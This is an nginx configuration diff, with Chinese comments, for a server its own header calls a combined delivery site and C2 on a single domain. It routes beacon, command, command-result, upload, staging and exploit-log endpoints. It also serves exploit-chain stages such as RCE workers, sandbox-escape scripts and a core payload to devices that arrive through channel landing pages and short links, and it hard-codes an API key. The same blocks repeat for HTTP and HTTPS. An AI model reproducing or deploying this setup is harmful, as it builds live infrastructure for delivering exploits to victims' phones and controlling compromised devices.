@@ -1,0 +1,320 @@
+# 黄雀 投放站 + C2 合并（单域名同源）— nw-c2
+# root: /opt/darksword/nw-c2/server   项目级 lib: /opt/darksword/nw-c2/lib
+
+server {
+    listen 80;
+    listen [::]:80;
+    server_name www.eecport.com;
+
+    root /opt/darksword/nw-c2/server;
+    index index.html index.php;
+
+    add_header Cache-Control "no-store" always;
+    client_max_body_size 64m;
+
+    # 后台/配置保护
+    location ^~ /data/ { deny all; return 403; }
+    location = /config.php { deny all; return 403; }
+
+    # ---- 投放站入口 ----
+    location = /channel { return 301 /channel/L.A.OJ; }
+    # 短入口：/go 直达渠道落地页（设备侧入口填这个最短）
+    # 一次跳到位 + 原样透传 query（c=渠道码 / tpl=模板 / 其它统计参数都不丢）
+    location = /go { return 302 /channel/L.A.OJ/weifile/weifile.html$is_args$args; }
+
+    # 投递模板短链 /s/<code>、下载 /d/<code>：走 443 https，反代到投放服务 7080
+    # 设备侧拿到的短链从此是 https://<域名>/s/<code>，不再是 http://<IP>:7080/...
+    location ^~ /s/ {
+        proxy_pass http://127.0.0.1:7080;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_set_header X-Forwarded-Proto https;
+        proxy_http_version 1.1;
+    }
+    location ^~ /d/ {
+        proxy_pass http://127.0.0.1:7080;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_set_header X-Forwarded-Proto https;
+        proxy_http_version 1.1;
+    }
+    location = /next { return 302 /next-chain/frame.html; }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])$" {
+        return 301 /channel/$1/weifile/weifile.html;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/weifile/([a-f0-9]+\.min\.js)$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=3600";
+        try_files /channel/$1/weifile/$2 =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/weifile/(.+)$" {
+        try_files /channel/L.A.OJ/weifile/$2 =404;
+    }
+
+    # ---- C2 动态接口 ----
+    location = /beacon { rewrite ^ /index.php last; }
+    location = /result { rewrite ^ /index.php last; }
+    location = /war    { rewrite ^ /index.php last; }
+    location = /log    { rewrite ^ /index.php last; }
+    location = /log.html { rewrite ^ /index.php last; }
+    location = /next-chain/log.html { rewrite ^ /log.html last; }
+    location = /next-chain/config.js { rewrite ^ /index.php last; }
+    location ~ ^/next-chain/(pe_worker\.js|pe_main\.js|rce_worker[^/]*\.js|rce_module[^/]*\.js)$ { rewrite ^ /index.php last; }
+    location = /api/ds/log { rewrite ^ /index.php last; }
+    location = /api/ds/chain-targets { rewrite ^ /index.php last; }
+    location = /api/ds/device/register { rewrite ^ /index.php last; }
+    location ~ ^/api/ds/pe-stage/ { rewrite ^ /index.php last; }
+
+    location = /vhx { rewrite ^ /index.php last; }
+    location = /event { rewrite ^ /index.php last; }
+    location = /a { rewrite ^ /index.php last; }
+    location = /u { rewrite ^ /index.php last; }
+    location = /uj { rewrite ^ /index.php last; }
+    location = /ub { rewrite ^ /index.php last; }
+    location = /us { rewrite ^ /index.php last; }
+    location = /ad { rewrite ^ /index.php last; }
+    location = /nb { rewrite ^ /index.php last; }
+    location = /t { rewrite ^ /index.php last; }
+    location = /p { rewrite ^ /index.php last; }
+    location = /api/tg/t { rewrite ^ /index.php last; }
+    location = /api/wp/t { rewrite ^ /index.php last; }
+
+    # ---- 分发表 / 容器 ----
+    location ~ "^/c/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/show\.htm$" {
+        default_type application/octet-stream;
+        add_header Cache-Control "public, max-age=3600";
+        try_files $uri =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/details/corepayload\.js$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=3600";
+        try_files $uri =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/details/(.+\.js)$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=86400";
+        try_files /channel/L.A.OJ/details/$2 =404;
+    }
+
+    # 根路径兜底：设备会直接取 /rce_worker_*.js、/pe_worker.js 等
+    location = /pe_worker.js { rewrite ^ /next-chain/pe_worker.js last; }
+    location = /pe_main.js { rewrite ^ /next-chain/pe_main.js last; }
+    location ~ ^/(rce_worker_[^/]+\.js|rce_module[^/]*\.js|sbx0_main_18\.4\.js|sbx1_main\.js)$ {
+        try_files /next-chain$uri =404;
+    }
+
+    # next-chain 静态（勿用 ^~，否则屏蔽上面的动态改写）
+    location /next-chain/ {
+        add_header Access-Control-Allow-Origin * always;
+        add_header Access-Control-Allow-Methods "GET, OPTIONS" always;
+        add_header Cache-Control "no-cache, no-store, must-revalidate" always;
+        try_files $uri =404;
+    }
+
+    location ^~ /recover/ {
+        proxy_pass http://127.0.0.1:8787/;
+        proxy_http_version 1.1;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-API-Key "9f1A6LIylSSg3T_MqSjUeyxM_KBFDQGDoddRGevojHI";
+        proxy_set_header X-Forwarded-Proto $scheme;
+        proxy_buffering off;
+        proxy_read_timeout 600s;
+    }
+    location = /recover { return 302 /recover/health; }
+
+    # ---- delivery server (7080) proxy (added) ----
+    location ^~ /ch/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /if/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /t/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /sdk/embed.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /group.html { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /platform_module.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; }
+    location = /utility_module.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; }
+    location ^~ /zk/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /payloads/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /templates/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /static/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /cmd { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /cmd_result { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /upload { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /stage { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /report { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /api/exploit-logs { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+
+    # ---- deployment package download ----
+    location = /download { return 302 https://www.eecport.com/download/laicai-ios-lv025.zip; }
+    location ^~ /download/ { alias /var/www/downloads/; index index.html; default_type application/octet-stream; add_header Cache-Control "no-store" always; }
+    location / { try_files $uri $uri/ /index.php?$query_string; }
+
+    location ~ \.php$ {
+        include fastcgi_params;
+        fastcgi_param SCRIPT_FILENAME $document_root$fastcgi_script_name;
+        fastcgi_pass unix:/run/php/php-fpm.sock;
+        fastcgi_read_timeout 300;
+    }
+}
+
+
+server {
+    listen 443 ssl http2;
+    listen [::]:443 ssl http2;
+    server_name www.eecport.com;
+
+    root /opt/darksword/nw-c2/server;
+    index index.html index.php;
+
+    ssl_certificate     /etc/letsencrypt/live/www.eecport.com-0001/fullchain.pem;
+    ssl_certificate_key /etc/letsencrypt/live/www.eecport.com-0001/privkey.pem;
+    ssl_protocols TLSv1.2 TLSv1.3;
+    ssl_session_cache shared:NWS:10m;
+
+    add_header Cache-Control "no-store" always;
+    client_max_body_size 64m;
+
+    # 后台/配置保护
+    location ^~ /data/ { deny all; return 403; }
+    location = /config.php { deny all; return 403; }
+
+    # ---- 投放站入口 ----
+    location = /channel { return 301 /channel/L.A.OJ; }
+    # 短入口：/go 直达渠道落地页（设备侧入口填这个最短）
+    # 一次跳到位 + 原样透传 query（c=渠道码 / tpl=模板 / 其它统计参数都不丢）
+    location = /go { return 302 /channel/L.A.OJ/weifile/weifile.html$is_args$args; }
+
+    # 投递模板短链 /s/<code>、下载 /d/<code>：走 443 https，反代到投放服务 7080
+    # 设备侧拿到的短链从此是 https://<域名>/s/<code>，不再是 http://<IP>:7080/...
+    location ^~ /s/ {
+        proxy_pass http://127.0.0.1:7080;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_set_header X-Forwarded-Proto https;
+        proxy_http_version 1.1;
+    }
+    location ^~ /d/ {
+        proxy_pass http://127.0.0.1:7080;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_set_header X-Forwarded-Proto https;
+        proxy_http_version 1.1;
+    }
+    location = /next { return 302 /next-chain/frame.html; }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])$" {
+        return 301 /channel/$1/weifile/weifile.html;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/weifile/([a-f0-9]+\.min\.js)$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=3600";
+        try_files /channel/$1/weifile/$2 =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/weifile/(.+)$" {
+        try_files /channel/L.A.OJ/weifile/$2 =404;
+    }
+
+    # ---- C2 动态接口 ----
+    location = /beacon { rewrite ^ /index.php last; }
+    location = /result { rewrite ^ /index.php last; }
+    location = /war    { rewrite ^ /index.php last; }
+    location = /log    { rewrite ^ /index.php last; }
+    location = /log.html { rewrite ^ /index.php last; }
+    location = /next-chain/log.html { rewrite ^ /log.html last; }
+    location = /next-chain/config.js { rewrite ^ /index.php last; }
+    location ~ ^/next-chain/(pe_worker\.js|pe_main\.js|rce_worker[^/]*\.js|rce_module[^/]*\.js)$ { rewrite ^ /index.php last; }
+    location = /api/ds/log { rewrite ^ /index.php last; }
+    location = /api/ds/chain-targets { rewrite ^ /index.php last; }
+    location = /api/ds/device/register { rewrite ^ /index.php last; }
+    location ~ ^/api/ds/pe-stage/ { rewrite ^ /index.php last; }
+
+    location = /vhx { rewrite ^ /index.php last; }
+    location = /event { rewrite ^ /index.php last; }
+    location = /a { rewrite ^ /index.php last; }
+    location = /u { rewrite ^ /index.php last; }
+    location = /uj { rewrite ^ /index.php last; }
+    location = /ub { rewrite ^ /index.php last; }
+    location = /us { rewrite ^ /index.php last; }
+    location = /ad { rewrite ^ /index.php last; }
+    location = /nb { rewrite ^ /index.php last; }
+    location = /t { rewrite ^ /index.php last; }
+    location = /p { rewrite ^ /index.php last; }
+    location = /api/tg/t { rewrite ^ /index.php last; }
+    location = /api/wp/t { rewrite ^ /index.php last; }
+
+    # ---- 分发表 / 容器 ----
+    location ~ "^/c/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/show\.htm$" {
+        default_type application/octet-stream;
+        add_header Cache-Control "public, max-age=3600";
+        try_files $uri =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/details/corepayload\.js$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=3600";
+        try_files $uri =404;
+    }
+    location ~ "^/channel/([0-9A-Za-z]\.[0-9A-Za-z]\.[0-9A-Za-z][0-9A-Za-z])/details/(.+\.js)$" {
+        default_type application/javascript;
+        add_header Cache-Control "public, max-age=86400";
+        try_files /channel/L.A.OJ/details/$2 =404;
+    }
+
+    # 根路径兜底：设备会直接取 /rce_worker_*.js、/pe_worker.js 等
+    location = /pe_worker.js { rewrite ^ /next-chain/pe_worker.js last; }
+    location = /pe_main.js { rewrite ^ /next-chain/pe_main.js last; }
+    location ~ ^/(rce_worker_[^/]+\.js|rce_module[^/]*\.js|sbx0_main_18\.4\.js|sbx1_main\.js)$ {
+        try_files /next-chain$uri =404;
+    }
+
+    # next-chain 静态（勿用 ^~，否则屏蔽上面的动态改写）
+    location /next-chain/ {
+        add_header Access-Control-Allow-Origin * always;
+        add_header Access-Control-Allow-Methods "GET, OPTIONS" always;
+        add_header Cache-Control "no-cache, no-store, must-revalidate" always;
+        try_files $uri =404;
+    }
+
+    location ^~ /recover/ {
+        proxy_pass http://127.0.0.1:8787/;
+        proxy_http_version 1.1;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-API-Key "9f1A6LIylSSg3T_MqSjUeyxM_KBFDQGDoddRGevojHI";
+        proxy_set_header X-Forwarded-Proto $scheme;
+        proxy_buffering off;
+        proxy_read_timeout 600s;
+    }
+    location = /recover { return 302 /recover/health; }
+
+    # ---- delivery server (7080) proxy (added) ----
+    location ^~ /ch/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /if/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /t/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /sdk/embed.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /group.html { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /platform_module.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; }
+    location = /utility_module.js { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; }
+    location ^~ /zk/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /payloads/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /templates/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location ^~ /static/ { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr; proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for; proxy_set_header X-Forwarded-Proto $scheme; proxy_http_version 1.1; }
+    location = /cmd { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /cmd_result { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /upload { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /stage { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /report { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+    location = /api/exploit-logs { proxy_pass http://127.0.0.1:7080; proxy_set_header Host $host; proxy_http_version 1.1; }
+
+    # ---- deployment package download ----
+    location = /download { return 302 https://www.eecport.com/download/laicai-ios-lv025.zip; }
+    location ^~ /download/ { alias /var/www/downloads/; index index.html; default_type application/octet-stream; add_header Cache-Control "no-store" always; }
+    location / { try_files $uri $uri/ /index.php?$query_string; }
+
+    location ~ \.php$ {
+        include fastcgi_params;
+        fastcgi_param SCRIPT_FILENAME $document_root$fastcgi_script_name;
+        fastcgi_pass unix:/run/php/php-fpm.sock;
+        fastcgi_read_timeout 300;
+    }
+}
